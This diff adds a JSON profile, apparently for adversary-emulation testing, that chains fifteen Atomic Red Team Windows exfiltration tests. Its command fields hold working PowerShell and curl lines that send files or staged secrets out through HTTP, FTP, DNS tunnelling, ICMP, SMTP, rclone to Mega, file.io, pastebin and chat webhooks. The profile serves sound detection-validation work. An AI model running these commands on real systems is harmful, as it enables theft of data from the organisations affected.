@@ -1,0 +1,156 @@
+{
+  "profile_id": "full_chain_exfiltration",
+  "name": "Complete Exfiltration Sequence",
+  "tactical_phase": "Exfiltration",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Comprehensive validation profile executing all 15 Windows-native tests across 8 techniques for exfiltration.",
+  "technique_ids": [
+    "T1020",
+    "T1041",
+    "T1048",
+    "T1048.002",
+    "T1048.003",
+    "T1567.002",
+    "T1567.003",
+    "T1567.004"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14,
+    15
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1020",
+      "technique_name": "Automated Exfiltration",
+      "name": "IcedID Botnet HTTP PUT",
+      "auto_generated_guid": "9c780d3d-3a14-4278-8ee5-faaeb2ccfbe0",
+      "executor": "powershell",
+      "command": "$fileName = \"#{file}\"\n$url = \"#{domain}\"\n$file = New-Item -Force $fileName -Value \"This is ART IcedID Botnet Exfil Test\"\n$contentType = \"application/octet-stream\"\ntry {Invoke-WebRequest -Uri $url -Method Put -ContentType $contentType -InFile $fileName} catch{}"
+    },
+    {
+      "technique_id": "T1020",
+      "technique_name": "Automated Exfiltration",
+      "name": "Exfiltration via Encrypted FTP",
+      "auto_generated_guid": "5b380e96-b0ef-4072-8a8e-f194cb9eb9ac",
+      "executor": "powershell",
+      "command": "$sampleData = \"Sample data for exfiltration test\"\nSet-Content -Path \"#{sampleFile}\" -Value $sampleData\n$ftpUrl = \"#{ftpServer}\"\n$creds = Get-Credential -Credential \"#{credentials}\"\nInvoke-WebRequest -Uri $ftpUrl -Method Put -InFile \"#{sampleFile}\" -Credential $creds\n"
+    },
+    {
+      "technique_id": "T1041",
+      "technique_name": "Exfiltration Over C2 Channel",
+      "name": "C2 Data Exfiltration",
+      "auto_generated_guid": "d1253f6e-c29b-49dc-b466-2147a6191932",
+      "executor": "powershell",
+      "command": "if(-not (Test-Path #{filepath})){ \n  1..100 | ForEach-Object { Add-Content -Path #{filepath} -Value \"This is line $_.\" }\n}\n[System.Net.ServicePointManager]::Expect100Continue = $false\n$filecontent = Get-Content -Path #{filepath}\nInvoke-WebRequest -Uri #{destination_url} -Method POST -Body $filecontent -DisableKeepAlive\n"
+    },
+    {
+      "technique_id": "T1041",
+      "technique_name": "Exfiltration Over C2 Channel",
+      "name": "Text Based Data Exfiltration using DNS subdomains",
+      "auto_generated_guid": "c9207f3e-213d-4cc7-ad2a-7697a7237df9",
+      "executor": "powershell",
+      "command": "$dnsServer = \"#{dns_server}\"\n$exfiltratedData = \"#{exfiltrated_data}\"\n$chunkSize = #{chunk_size}\n\n$encodedData = [System.Text.Encoding]::UTF8.GetBytes($exfiltratedData)\n$encodedData = [Convert]::ToBase64String($encodedData)\n$chunks = $encodedData -split \"(.{$chunkSize})\"\n\nforeach ($chunk in $chunks) {\n    $dnsQuery = $chunk + \".\" + $dnsServer\n    Resolve-DnsName -Name $dnsQuery\n    Start-Sleep -Seconds 5\n}\n"
+    },
+    {
+      "technique_id": "T1048",
+      "technique_name": "Exfiltration Over Alternative Protocol",
+      "name": "DNSExfiltration (doh)",
+      "auto_generated_guid": "c943d285-ada3-45ca-b3aa-7cd6500c6a48",
+      "executor": "powershell",
+      "command": "Import-Module \"#{ps_module}\"\nInvoke-DNSExfiltrator -i \"#{ps_module}\" -d #{domain} -p #{password} -doh #{doh} -t #{time} #{encoding}\n"
+    },
+    {
+      "technique_id": "T1048.002",
+      "technique_name": "Exfiltration Over Alternative Protocol - Exfiltration Over Asymmetric Encrypted Non-C2 Protocol",
+      "name": "Exfiltrate data HTTPS using curl windows",
+      "auto_generated_guid": "1cdf2fb0-51b6-4fd8-96af-77020d5f1bf0",
+      "executor": "command_prompt",
+      "command": "#{curl_path} -k -F \"file=@#{input_file}\" https://file.io/\n"
+    },
+    {
+      "technique_id": "T1048.003",
+      "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated Non-C2 Protocol",
+      "name": "Exfiltration Over Alternative Protocol - ICMP",
+      "auto_generated_guid": "dd4b4421-2e25-4593-90ae-7021947ad12e",
+      "executor": "powershell",
+      "command": "$ping = New-Object System.Net.Networkinformation.ping; foreach($Data in Get-Content -Path #{input_file} -Encoding Byte -ReadCount 1024) { $ping.Send(\"#{ip_address}\", 1500, $Data) }\n"
+    },
+    {
+      "technique_id": "T1048.003",
+      "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated Non-C2 Protocol",
+      "name": "Exfiltration Over Alternative Protocol - HTTP",
+      "auto_generated_guid": "6aa58451-1121-4490-a8e9-1dada3f1c68c",
+      "executor": "powershell",
+      "command": "$content = Get-Content #{input_file}\nInvoke-WebRequest -Uri #{ip_address} -Method POST -Body $content\n"
+    },
+    {
+      "technique_id": "T1048.003",
+      "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated Non-C2 Protocol",
+      "name": "Exfiltration Over Alternative Protocol - SMTP",
+      "auto_generated_guid": "ec3a835e-adca-4c7c-88d2-853b69c11bb9",
+      "executor": "powershell",
+      "command": "Send-MailMessage -From #{sender} -To #{receiver} -Subject \"T1048.003 Atomic Test\" -Attachments #{input_file} -SmtpServer #{smtp_server}\n"
+    },
+    {
+      "technique_id": "T1048.003",
+      "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated Non-C2 Protocol",
+      "name": "MAZE FTP Upload",
+      "auto_generated_guid": "57799bc2-ad1e-4130-a793-fb0c385130ba",
+      "executor": "powershell",
+      "command": "$Dir_to_copy = \"$env:windir\\temp\"\n$ftp = \"ftp://#{ftp_server}/\"\n$web_client = New-Object System.Net.WebClient\n$web_client.Credentials = New-Object System.Net.NetworkCredential('#{username}', '#{password}')\nif (test-connection -count 1 -computername \"#{ftp_server}\" -quiet)\n{foreach($file in (dir $Dir_to_copy \"*.7z\"))\n{echo \"Uploading $file...\"\n$uri = New-Object System.Uri($ftp+$file.name)\n$web_client.UploadFile($uri, $file.FullName)}}\nelse\n{echo \"FTP Server Unreachable. Please verify the server address in input args and try again.\"}\n"
+    },
+    {
+      "technique_id": "T1048.003",
+      "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated Non-C2 Protocol",
+      "name": "Exfiltration Over Alternative Protocol - FTP - Rclone",
+      "auto_generated_guid": "b854eb97-bf9b-45ab-a1b5-b94e4880c56b",
+      "executor": "powershell",
+      "command": "$rclone_bin = Get-ChildItem C:\\Users\\Public\\Downloads\\ -Recurse -Include \"rclone.exe\" | Select-Object -ExpandProperty FullName\n$exfil_pack = Get-ChildItem C:\\Users\\Public\\Downloads\\ -Recurse -Include \"exfil.zip\" | Select-Object -ExpandProperty FullName\n&$rclone_bin config create ftpserver \"ftp\" \"host\" #{ftp_server} \"port\" #{ftp_port} \"user\" #{ftp_user} \"pass\" #{ftp_pass}\n&$rclone_bin copy --max-age 2y $exfil_pack ftpserver --bwlimit 2M -q --ignore-existing --auto-confirm --multi-thread-streams 12 --transfers 12 -P --ftp-no-check-certificate"
+    },
+    {
+      "technique_id": "T1567.002",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+      "name": "Exfiltrate data with rclone to cloud Storage - Mega (Windows)",
+      "auto_generated_guid": "8529ee44-279a-4a19-80bf-b846a40dda58",
+      "executor": "powershell",
+      "command": "New-Item #{rclone_config_path}\\rclone -ItemType directory\nNew-Item #{rclone_config_path}\\rclone\\rclone.conf\ncd \"#{rclone_path}\"\n.\\rclone.exe config create #{remote_share} mega\nset-Content #{rclone_config_path}\\rclone\\rclone.conf \"[#{remote_share}] `n type = mega `n user = #{mega_user_account} `n pass = #{mega_user_password}\"\n.\\rclone.exe copy --max-size 1700k \"#{dir_to_copy}\" #{remote_share}:test -v\n"
+    },
+    {
+      "technique_id": "T1567.003",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration to Text Storage Sites",
+      "name": "Exfiltrate data with HTTP POST to text storage sites - pastebin.com (Windows)",
+      "auto_generated_guid": "c2e8ab6e-431e-460a-a2aa-3bc6a32022e3",
+      "executor": "powershell",
+      "command": "$apiKey = \"#{api_key}\"\n$content = \"secrets, api keys, passwords...\"\n$url = \"https://pastebin.com/api/api_post.php\"\n$postData = @{\n  api_dev_key   = $apiKey\n  api_option    = \"paste\"\n  api_paste_code = $content\n}\n$response = Invoke-RestMethod -Uri $url -Method Post -Body $postData\nWrite-Host \"Your paste URL: $response\"\n"
+    },
+    {
+      "technique_id": "T1567.004",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+      "name": "Exfiltrate staged data to a Discord webhook (PowerShell)",
+      "auto_generated_guid": "f0057c81-24dc-4a2e-b658-5809c242180b",
+      "executor": "powershell",
+      "command": "\"secrets, api keys, passwords - T1567.004 atomic test\" | Out-File -FilePath \"#{staged_file}\" -Encoding ascii\n$body = @{ content = (Get-Content -Raw \"#{staged_file}\") } | ConvertTo-Json\nInvoke-RestMethod -Uri \"#{webhook_url}\" -Method Post -ContentType 'application/json' -Body $body\n"
+    },
+    {
+      "technique_id": "T1567.004",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+      "name": "Exfiltrate staged data to a Microsoft Teams webhook (PowerShell)",
+      "auto_generated_guid": "35ad6590-2207-4b14-bf8f-9899470d7156",
+      "executor": "powershell",
+      "command": "\"secrets, api keys, passwords - T1567.004 atomic test\" | Out-File -FilePath \"#{staged_file}\" -Encoding ascii\n$body = @{ text = (Get-Content -Raw \"#{staged_file}\") } | ConvertTo-Json\nInvoke-RestMethod -Uri \"#{webhook_url}\" -Method Post -ContentType 'application/json' -Body $body\n"
+    }
+  ]
+}
